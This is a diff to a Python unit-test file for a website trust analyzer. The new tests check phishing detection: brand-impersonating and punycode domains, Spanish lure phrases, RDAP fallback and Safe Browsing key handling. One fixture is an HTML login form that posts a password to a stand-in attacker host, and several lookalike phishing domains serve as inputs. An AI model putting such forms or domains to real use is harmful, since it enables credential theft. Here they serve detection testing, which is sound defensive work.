@@ -40,7 +40,10 @@ class AnalyzerTests(unittest.TestCase):
                 country=None,
             )
 
-        with patch("urlv.web.site.whois.whois", noisy_whois):
+        with (
+            patch("urlv.web.site.whois.whois", noisy_whois),
+            patch.object(analyzer, "_rdap_creation_date", return_value=None),
+        ):
             analyzer._check_domain_info()
 
         self.assertEqual(analyzer.results["domain"]["warning"], "socket warning")
@@ -1026,7 +1029,7 @@ class SecurityRegressionTests(unittest.TestCase):
             "<HttpError 400 when requesting https://safebrowsing.googleapis.com/v4/"
             f"threatMatches:find?key={secret}&alt=json returned \"API key not valid\">"
         )
-        with patch("urlv.web.feeds.googleapiclient.discovery.build", side_effect=RuntimeError(leak)):
+        with patch("urlv.web.feeds.requests.post", side_effect=RuntimeError(leak)):
             analyzer._check_phishing_api()
         analyzer._calculate_trust_score()
 
@@ -1554,3 +1557,143 @@ class LowFindingsRegressionTests(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class AccuracyAndSpeedTests(unittest.TestCase):
+    def _reputation(self, url):
+        analyzer = WebsiteTrustAnalyzer(url)
+        analyzer._check_reputation_indicators()
+        return analyzer.results["reputation"], analyzer.score_components[-1]
+
+    def test_reputation_never_fetches_the_public_suffix_list(self):
+        # tldextract.extract() downloads the suffix list; the check must use
+        # the offline extractor instead.
+        with patch("tldextract.extract", side_effect=AssertionError("network")):
+            rep, _ = self._reputation("a.example.co.uk")
+        self.assertEqual(rep["subdomain_count"], 1)
+
+    def test_brand_in_subdomain_of_other_domain_is_flagged(self):
+        rep, component = self._reputation("paypal.com.secure-check.xyz")
+        self.assertIn("paypal", rep["brand_impersonation"])
+        self.assertTrue(rep["suspicious_tld"])
+        self.assertEqual(component.status, "danger")
+
+    def test_brand_glued_to_lure_word_is_flagged(self):
+        rep, _ = self._reputation("santander-verify.com")
+        self.assertEqual(rep["brand_impersonation"], ["santander"])
+        self.assertEqual(rep["phishing_words"], ["verify"])
+
+    def test_legitimate_brand_hosts_are_not_flagged(self):
+        for url in ("login.paypal.com", "google-analytics.com", "mail.google.com", "www.bbva.es"):
+            rep, component = self._reputation(url)
+            self.assertEqual(rep["brand_impersonation"], [], url)
+            self.assertEqual(component.status, "ok", url)
+
+    def test_punycode_and_ip_hosts_are_penalized(self):
+        rep, component = self._reputation("xn--pypal-4ve.com")
+        self.assertTrue(rep["punycode"])
+        self.assertLess(component.score, 10)
+        rep, component = self._reputation("http://192.0.2.10/login")
+        self.assertTrue(rep["is_ip"])
+        self.assertLess(component.score, 8)
+
+    def test_password_form_posting_to_another_domain_is_danger(self):
+        analyzer = WebsiteTrustAnalyzer("example.com")
+        analyzer._fetch_url = lambda: SimpleNamespace(
+            url="https://example.com/login",
+            text="<form action='https://collector.evil.test/p.php'><input type='password'></form>"
+            "<p>privacy terms contact</p>",
+        )
+        analyzer._check_content_analysis()
+
+        component = analyzer.score_components[-1]
+        self.assertEqual(component.status, "danger")
+        self.assertLessEqual(component.score, 2)
+        self.assertIn("collector.evil.test", analyzer.results["content"]["credential_form_risks"][0])
+
+    def test_same_site_password_form_is_fine(self):
+        analyzer = WebsiteTrustAnalyzer("example.com")
+        analyzer._fetch_url = lambda: SimpleNamespace(
+            url="https://www.example.com/login",
+            text="<form action='/session'><input type='password'></form><p>click here for the prize</p>",
+        )
+        analyzer._check_content_analysis()
+
+        self.assertEqual(analyzer.results["content"]["credential_form_risks"], [])
+        self.assertEqual(analyzer.score_components[-1].status, "ok")
+
+    def test_spanish_phishing_phrases_are_detected(self):
+        analyzer = WebsiteTrustAnalyzer("example.com")
+        analyzer._fetch_url = lambda: SimpleNamespace(
+            text="<p>Su cuenta ha sido suspendida. Verifique su cuenta hoy.</p>"
+        )
+        analyzer._check_content_analysis()
+
+        self.assertEqual(len(analyzer.results["content"]["suspicious_patterns"]), 2)
+        self.assertEqual(analyzer.score_components[-1].status, "warning")
+
+    def test_whois_uses_oldest_creation_date(self):
+        import datetime as dt
+
+        analyzer = WebsiteTrustAnalyzer("example.com")
+        result = SimpleNamespace(
+            creation_date=[dt.datetime(2024, 1, 1), dt.datetime(1999, 5, 1)],
+            expiration_date=None, registrar=None, country=None,
+        )
+        with patch("urlv.web.site.whois.whois", lambda _d: result):
+            analyzer._check_domain_info()
+        self.assertTrue(analyzer.results["domain"]["creation_date"].startswith("1999-05-01"))
+
+    def test_rdap_fills_in_when_whois_fails(self):
+        import datetime as dt
+
+        analyzer = WebsiteTrustAnalyzer("example.dev")
+
+        def broken_whois(_d):
+            raise ConnectionError("port 43 blocked")
+
+        with (
+            patch("urlv.web.site.whois.whois", broken_whois),
+            patch.object(analyzer, "_rdap_creation_date", return_value=dt.datetime(2010, 1, 1)),
+        ):
+            analyzer._check_domain_info()
+
+        self.assertEqual(analyzer.results["domain"]["age_source"], "rdap")
+        self.assertEqual(analyzer.score_components[-1].score, 20)
+
+    def test_rdap_reads_registration_event(self):
+        analyzer = WebsiteTrustAnalyzer("blog.example.dev")
+        bootstrap = json.dumps({"services": [[["dev"], ["https://rdap.example/"]]]})
+        response = SimpleNamespace(status_code=200, json=lambda: {"events": [
+            {"eventAction": "last changed", "eventDate": "2024-01-01T00:00:00Z"},
+            {"eventAction": "registration", "eventDate": "2012-03-04T00:00:00Z"},
+        ]})
+        with (
+            patch.object(analyzer, "_read_text_cache", return_value=bootstrap),
+            patch("urlv.web.site.requests.get", return_value=response) as get,
+        ):
+            created = analyzer._rdap_creation_date()
+
+        self.assertEqual(created.year, 2012)
+        self.assertEqual(get.call_args[0][0], "https://rdap.example/domain/example.dev")
+
+    def test_rdap_is_skipped_offline(self):
+        analyzer = WebsiteTrustAnalyzer("example.dev", offline=True)
+        with patch("urlv.web.site.requests.get") as get:
+            self.assertIsNone(analyzer._rdap_creation_date())
+        get.assert_not_called()
+
+    def test_safe_browsing_uses_rest_with_key_in_header(self):
+        analyzer = WebsiteTrustAnalyzer("example.com", api_key="k-123")
+        analyzer._http_response = SimpleNamespace(url="https://example.com")
+        response = SimpleNamespace(
+            raise_for_status=lambda: None,
+            json=lambda: {"matches": [{"threatType": "SOCIAL_ENGINEERING"}]},
+        )
+        with patch("urlv.web.feeds.requests.post", return_value=response) as post:
+            analyzer._check_phishing_api()
+
+        self.assertEqual(post.call_args.kwargs["headers"], {"X-Goog-Api-Key": "k-123"})
+        self.assertNotIn("k-123", post.call_args[0][0])
+        self.assertTrue(analyzer.results["safe_browsing"]["threats_detected"])
+        self.assertEqual(analyzer.blacklist_hits[0]["detail"], "SOCIAL_ENGINEERING")
